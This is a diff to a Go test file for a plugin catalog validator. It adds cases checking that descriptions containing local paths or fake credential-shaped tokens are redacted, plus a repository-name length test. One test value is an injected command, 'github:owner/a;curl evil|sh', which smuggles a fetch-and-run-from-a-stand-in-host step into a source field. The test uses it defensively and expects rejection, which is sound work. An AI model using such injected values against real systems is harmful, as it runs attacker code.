@@ -56,6 +56,7 @@ func TestSnapshotRejectsInvalidCatalogs(t *testing.T) {
 		"duplicate":            func(value *Catalog) { value.Plugins[1] = value.Plugins[0] },
 		"command injection":    func(value *Catalog) { value.Plugins[1].Source = "github:owner/a;curl evil|sh" },
 		"zero repository id":   func(value *Catalog) { value.Plugins[0].RepositoryID = "042" },
+		"long repository name": func(value *Catalog) { value.Plugins[1].Source = "github:owner/" + strings.Repeat("z", 101) },
 		"uppercase commit":     func(value *Catalog) { value.Plugins[0].Commit = strings.Repeat("A", 40) },
 		"short commit":         func(value *Catalog) { value.Plugins[0].Commit = "abc1234" },
 		"tag mismatch":         func(value *Catalog) { value.Plugins[0].Tag = "v9.9.9" },
@@ -107,21 +108,34 @@ func TestSnapshotRejectsNonCanonicalDocuments(t *testing.T) {
 
 func TestSafeDescription(t *testing.T) {
 	for input, want := range map[string]string{
-		"  Finds\n\tfacts.  ":                  "Finds facts.",
-		"<b>bold</b> & more":                   "<b>bold</b> & more",
-		"right\u202eto-left":                   "",
-		"invalid \xff byte":                    "",
-		"token ghp_" + strings.Repeat("a", 36): "",
-		"key AKIA" + strings.Repeat("Z", 16):   "",
-		"see /Users/someone/notes":             "",
-		"read /tmp/catalog-notes.txt":          "",
-		"home ~/secrets":                       "",
-		`windows C:\Users\me`:                  "",
-		strings.Repeat("é", 512):               strings.Repeat("é", 512),
-		strings.Repeat("é", 513):               strings.Repeat("é", 512),
+		"  Finds\n\tfacts.  ":                           "Finds facts.",
+		"<b>bold</b> & more":                            "<b>bold</b> & more",
+		"right\u202eto-left":                            "",
+		"invalid \xff byte":                             "",
+		"token ghp_" + strings.Repeat("a", 36):          "",
+		"key AKIA" + strings.Repeat("Z", 16):            "",
+		"see /Users/someone/notes":                      "",
+		"read /tmp/catalog-notes.txt":                   "",
+		"home ~/secrets":                                "",
+		"run `/Users/me/bin`":                           "",
+		"path:/home/me/notes":                           "",
+		"a,/etc/passwd":                                 "",
+		"[/opt/me]":                                     "",
+		"open file:///Users/me/x":                       "",
+		"see https://example.com/docs":                  "see https://example.com/docs",
+		"Claude/Codex and/or Cursor":                    "Claude/Codex and/or Cursor",
+		"glpat-" + strings.Repeat("a", 20):              "",
+		"AIza" + strings.Repeat("b", 35):                "",
+		"ASIA" + strings.Repeat("C", 16):                "",
+		"npm_" + strings.Repeat("d", 36):                "",
+		"hf_" + strings.Repeat("e", 34):                 "",
+		"jwt eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxIn0.c2ln": "",
+		`windows C:\Users\me`:                           "",
+		strings.Repeat("é", 512):                        strings.Repeat("é", 512),
+		strings.Repeat("é", 513):                        strings.Repeat("é", 512),
 	} {
 		if got := safeDescription(input); got != want {
-			t.Fatalf("safeDescription(%q) = %q, want %q", input, got, want)
+			t.Errorf("safeDescription(%q) = %q, want %q", input, got, want)
 		}
 	}
 }
@@ -196,4 +210,12 @@ func rowSources(plugins []Plugin) []string {
 		names = append(names, plugin.Source)
 	}
 	return names
+}
+
+func TestSnapshotAcceptsMaximumRepositoryName(t *testing.T) {
+	value := validCatalog()
+	value.Plugins[1].Source = "github:owner/" + strings.Repeat("z", 100)
+	if _, err := Encode(value); err != nil {
+		t.Fatal(err)
+	}
 }
